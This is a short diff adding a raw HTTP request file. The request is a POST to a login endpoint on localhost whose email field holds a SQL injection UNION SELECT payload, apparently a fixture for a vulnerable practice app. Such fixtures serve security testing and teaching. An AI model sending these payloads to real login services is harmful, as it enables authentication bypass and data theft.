@@ -1,0 +1,10 @@
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: Mozilla/5.0 (X11; Linux x86_64)
+Accept-Encoding: identity
+Accept: application/json
+Connection: keep-alive
+Content-Type: application/json
+Content-Length: 52
+
+{"email": "' UNION SELECT 1,2,3--", "password": "x"}
